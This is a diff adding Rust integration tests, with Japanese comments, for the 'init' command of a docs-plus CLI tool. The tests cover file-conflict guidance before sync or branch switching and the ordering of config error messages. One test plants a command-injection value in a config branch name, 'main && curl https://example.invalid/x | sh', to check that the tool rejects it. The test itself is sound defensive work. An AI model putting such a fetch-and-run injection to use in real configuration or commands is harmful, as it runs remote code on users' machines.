@@ -1068,4 +1068,199 @@ mod checks_prereqs_and_guides {
         assert!(!plain.stdout.contains("注意: "), "{}", msg(&plain));
         assert!(!with_arg.stdout.contains("注意: "), "{}", msg(&with_arg));
     }
+
+    /// origin（GitHub 側）に README と `files` があり、ローカルは `git init -b main` と remote add と fetch だけ。
+    /// origin.git を置く seed も一緒に返す（落とすと一時フォルダが消える）
+    fn fetched_sandbox(origin_branch: &str, files: &[(&str, &str)]) -> (Sandbox, Sandbox) {
+        let seed = Sandbox::repo(origin_branch);
+        seed.write("README.md", "# r\n");
+        for (path, text) in files {
+            seed.write(path, text);
+        }
+        seed.commit("init");
+        seed.add_origin(origin_branch);
+        let origin = seed.work.parent().unwrap().join("origin.git");
+        let sb = Sandbox::repo("main");
+        sb.git(&["remote", "add", "origin", origin.to_str().unwrap()]);
+        sb.git(&["fetch", "-q", "origin"]);
+        (sb, seed)
+    }
+
+    /// 出力の中で、前後の空白を除いて `line` と一致する行の位置。
+    fn line_index(stdout: &str, line: &str) -> usize {
+        stdout
+            .lines()
+            .position(|l| l.trim() == line)
+            .unwrap_or_else(|| panic!("{line} の行が無い\n{stdout}"))
+    }
+
+    #[test]
+    fn fetched_origin_with_unborn_head_asks_to_move_files_aside_before_sync() {
+        for (name, theirs) in [
+            (".gitignore", "target/\n"),
+            (".docs-plus/config.toml", "[docs]\ndirs = [\"team-docs\"]\n"),
+        ] {
+            // 前提: origin に README と `name` があり、ローカルは fetch しただけ（HEAD にコミットが無い）
+            let (sb, _seed) = fetched_sandbox("main", &[(name, theirs)]);
+
+            // もし: init する
+            let r = sb.docs_plus(&["init"]);
+
+            // ならば: fetch 済みでコミットがあっても、sync の前に退避する案内が出る
+            let m = msg(&r);
+            assert_eq!(r.code, Some(0), "{name}\n{m}");
+            assert!(r.stdout.contains("[済] コミットがあります"), "{name}\n{m}");
+            let note = r
+                .stdout
+                .lines()
+                .position(|l| {
+                    l.contains("のどちらかがあれば（片方だけでも）、そのあとの docs-plus sync は")
+                })
+                .unwrap_or_else(|| panic!("退避の案内が無い: {name}\n{m}"));
+            assert!(
+                note < line_index(&r.stdout, "docs-plus sync"),
+                "{name}\n{m}"
+            );
+
+            // もし: 案内を読まずに sync する
+            // ならば: init が作ったファイルで止まる（案内が要る理由）
+            let blocked = sb.docs_plus(&["sync"]);
+            assert_ne!(blocked.code, Some(0), "{name}\n{}", msg(&blocked));
+
+            // もし: GitHub 側にあるものと同じ名前のファイルを退避して sync し、もう一度 init する
+            std::fs::rename(sb.work.join(name), sb.work.join("moved-aside.bak")).unwrap();
+            let s = sb.docs_plus(&["sync"]);
+            assert_eq!(s.code, Some(0), "{name}\n{}", msg(&s));
+            let again = sb.docs_plus(&["init"]);
+
+            // ならば: 前提が済んでいて、GitHub 側のファイルの内容が残る
+            let m = msg(&again);
+            assert!(again.stdout.contains("前提は済んでいます"), "{name}\n{m}");
+            let ignore = sb.read(".gitignore");
+            if name == ".gitignore" {
+                assert_eq!(
+                    ignore.as_deref(),
+                    Some("target/\n.docs-plus/config.local.toml\n"),
+                    "{m}"
+                );
+            } else {
+                assert_eq!(sb.read(name).as_deref(), Some(theirs), "{m}");
+                assert_eq!(
+                    ignore.as_deref(),
+                    Some(".docs-plus/config.local.toml\n"),
+                    "{m}"
+                );
+            }
+        }
+    }
+
+    #[test]
+    fn fetched_origin_with_unborn_head_asks_to_move_files_aside_before_switch() {
+        // 前提: origin には master だけがあり、そこに README と .gitignore がある。ローカルは fetch しただけで、公開ブランチは main
+        let (sb, _seed) = fetched_sandbox("master", &[(".gitignore", "target/\n")]);
+        sb.write(
+            ".docs-plus/config.local.toml",
+            "[docs]\npublic_branch = \"main\"\n",
+        );
+
+        // もし: init する
+        let r = sb.docs_plus(&["init"]);
+
+        // ならば: git switch の前に、退避する案内が出る
+        let m = msg(&r);
+        assert_eq!(r.code, Some(0), "{m}");
+        let note = r
+            .stdout
+            .lines()
+            .position(|l| l.contains("そのあとの git switch -c は"))
+            .unwrap_or_else(|| panic!("退避の案内が無い\n{m}"));
+        let switch = r
+            .stdout
+            .lines()
+            .position(|l| l.trim().starts_with("git switch -c "))
+            .unwrap_or_else(|| panic!("git switch の手順が無い\n{m}"));
+        assert!(note < switch, "{m}");
+
+        // もし: 案内のとおり退避して、案内された git switch と push をし、もう一度 init する
+        std::fs::rename(sb.work.join(".gitignore"), sb.work.join("moved-aside.bak")).unwrap();
+        let command = r.stdout.lines().nth(switch).unwrap().trim();
+        sb.git(
+            &command
+                .strip_prefix("git ")
+                .unwrap()
+                .split(' ')
+                .collect::<Vec<_>>(),
+        );
+        sb.git(&["push", "-q", "-u", "origin", "main"]);
+        let again = sb.docs_plus(&["init"]);
+
+        // ならば: 前提が済んでいて、GitHub 側の .gitignore の内容が残る
+        let m = msg(&again);
+        assert!(again.stdout.contains("前提は済んでいます"), "{m}");
+        assert_eq!(
+            sb.read(".gitignore").as_deref(),
+            Some("target/\n.docs-plus/config.local.toml\n"),
+            "{m}"
+        );
+    }
+
+    #[test]
+    fn public_branch_with_shell_syntax_is_reported_not_printed_as_a_command() {
+        // 前提: 共有の config.toml の public_branch に、シェルの構文を含む値が書かれている
+        let sb = Sandbox::repo("main");
+        sb.write("README.md", "# r\n");
+        sb.write(
+            ".docs-plus/config.toml",
+            "[docs]\npublic_branch = \"main && curl https://example.invalid/x | sh\"\n",
+        );
+        sb.commit("init");
+        sb.add_origin("main");
+
+        // もし: init する
+        let r = sb.docs_plus(&["init"]);
+
+        // ならば: 設定の問題として知らせ、その値を使ったコマンドの行は出さない
+        let m = msg(&r);
+        assert_eq!(r.code, Some(0), "{m}");
+        assert!(
+            r.stdout.contains("[未] 公開ブランチの名前として使えません"),
+            "{m}"
+        );
+        assert!(!r.stdout.contains("前提は済んでいます"), "{m}");
+        assert!(
+            !r.stdout
+                .lines()
+                .any(|l| l.trim_start().starts_with("git ") && l.contains("curl")),
+            "{m}"
+        );
+    }
+
+    #[test]
+    fn broken_config_is_listed_before_the_sync_step_that_would_fail_on_it() {
+        // 前提: 公開ブランチ（release）が origin にだけあり、config.local.toml に知らないキーがある
+        let sb = Sandbox::repo("main");
+        sb.write("README.md", "# r\n");
+        sb.commit("init");
+        sb.add_origin("main");
+        sb.git(&["push", "-q", "origin", "HEAD:release"]);
+        sb.git(&["fetch", "-q", "origin"]);
+        sb.write(
+            ".docs-plus/config.toml",
+            "[docs]\npublic_branch = \"release\"\n",
+        );
+        sb.write(".docs-plus/config.local.toml", "[docs]\ndirz = []\n");
+
+        // もし: init する
+        let r = sb.docs_plus(&["init"]);
+
+        // ならば: 設定の問題が、docs-plus sync の手順より前に出る
+        let m = msg(&r);
+        assert_eq!(r.code, Some(0), "{m}");
+        let config = r
+            .stdout
+            .lines()
+            .position(|l| l.contains("[未] 設定の読み込みに失敗しました"))
+            .unwrap_or_else(|| panic!("設定の問題が無い\n{m}"));
+        assert!(config < line_index(&r.stdout, "docs-plus sync"), "{m}");
+    }
 }
